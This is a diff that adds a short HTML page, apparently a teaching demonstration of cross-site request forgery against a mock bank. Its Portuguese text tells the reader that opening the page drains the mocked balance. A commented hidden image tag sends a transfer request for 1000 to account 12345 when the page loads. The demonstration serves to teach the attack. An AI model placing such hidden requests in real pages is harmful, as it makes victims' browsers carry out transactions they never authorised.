@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document</title>
+</head>
+<body>
+    <h1>CSRF</h1>
+    <p>Você pensa que não, mas só de abrir essa página você perdeu o saldo mockado em banco.php</p>
+
+    <!-- Esse é o código malicioso -->
+    <img src="transferir.php?conta_destino=12345&valor=1000" style="display:none">
+</body>
+</html>
